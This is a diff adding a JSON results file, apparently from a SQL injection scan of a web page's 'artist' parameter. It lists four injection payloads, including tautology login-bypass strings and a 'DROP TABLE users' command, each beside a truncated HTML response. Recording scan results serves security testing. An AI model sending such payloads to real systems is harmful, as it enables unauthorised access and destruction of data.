@@ -1,0 +1,22 @@
+[
+    {
+        "parametro": "artist",
+        "payload": "' OR '1'='1",
+        "respuesta": "<!DOCTYPE HTML PUBLIC \"-//W3C//DTD HTML 4.01 Transitional//EN\"\n\"http://www.w3.org/TR/html4/loose.dtd\">\n<html><!-- InstanceBegin template=\"/Templates/main_dynamic_template.dwt.php\" codeOutsideHTMLIsLoc"
+    },
+    {
+        "parametro": "artist",
+        "payload": "' OR 1=1--",
+        "respuesta": "<!DOCTYPE HTML PUBLIC \"-//W3C//DTD HTML 4.01 Transitional//EN\"\n\"http://www.w3.org/TR/html4/loose.dtd\">\n<html><!-- InstanceBegin template=\"/Templates/main_dynamic_template.dwt.php\" codeOutsideHTMLIsLoc"
+    },
+    {
+        "parametro": "artist",
+        "payload": "'; DROP TABLE users--",
+        "respuesta": "<!DOCTYPE HTML PUBLIC \"-//W3C//DTD HTML 4.01 Transitional//EN\"\n\"http://www.w3.org/TR/html4/loose.dtd\">\n<html><!-- InstanceBegin template=\"/Templates/main_dynamic_template.dwt.php\" codeOutsideHTMLIsLoc"
+    },
+    {
+        "parametro": "artist",
+        "payload": "' OR 'a'='a",
+        "respuesta": "<!DOCTYPE HTML PUBLIC \"-//W3C//DTD HTML 4.01 Transitional//EN\"\n\"http://www.w3.org/TR/html4/loose.dtd\">\n<html><!-- InstanceBegin template=\"/Templates/main_dynamic_template.dwt.php\" codeOutsideHTMLIsLoc"
+    }
+]
